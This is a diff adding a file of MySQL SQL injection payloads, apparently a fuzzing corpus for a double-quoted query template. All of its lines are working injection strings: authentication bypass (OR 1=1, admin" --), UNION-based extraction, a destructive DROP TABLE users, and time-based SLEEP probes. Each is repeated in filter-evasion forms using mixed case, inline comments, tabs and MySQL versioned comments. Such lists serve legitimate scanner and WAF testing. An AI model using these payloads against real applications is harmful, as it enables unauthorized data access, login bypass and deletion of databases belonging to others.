@@ -1,0 +1,39 @@
+# template: SELECT * FROM users WHERE name = "{{payload}}"
+# dialect: mysql
+# encoding: raw
+" OR "1"="1
+" Or "1"="1
+"/**/OR/**/"1"="1
+"	OR	"1"="1
+" OR 1=1 #
+" Or 1=1 #
+"/**/OR/**/1=1/**/#
+"	OR	1=1	#
+admin" --  
+AdMiN" --  
+admin"/**/--/**//**/
+admin"	--		
+" UNION SELECT 1,2 #
+" UnIoN sElEcT 1,2 #
+"/**/UNION/**/SELECT/**/1,2/**/#
+"	UNION	SELECT	1,2	#
+"; DROP TABLE users; #
+"; DrOp TaBlE uSeRs; #
+";/**/DROP/**/TABLE/**/users;/**/#
+";	DROP	TABLE	users;	#
+" AND SLEEP(5) #
+" AnD sLeEp(5) #
+"/**/AND/**/SLEEP(5)/**/#
+"	AND	SLEEP(5)	#
+" OR ""="
+" Or ""="
+"/**/OR/**/""="
+"	OR	""="
+x" OR "x"="x
+X" oR "x"="X
+x"/**/OR/**/"x"="x
+x"	OR	"x"="x
+"/*!50000UNION*/ SELECT 1 #
+"/*!50000UnIoN*/ sElEcT 1 #
+"/*!50000UNION*//**/SELECT/**/1/**/#
+"/*!50000UNION*/	SELECT	1	#
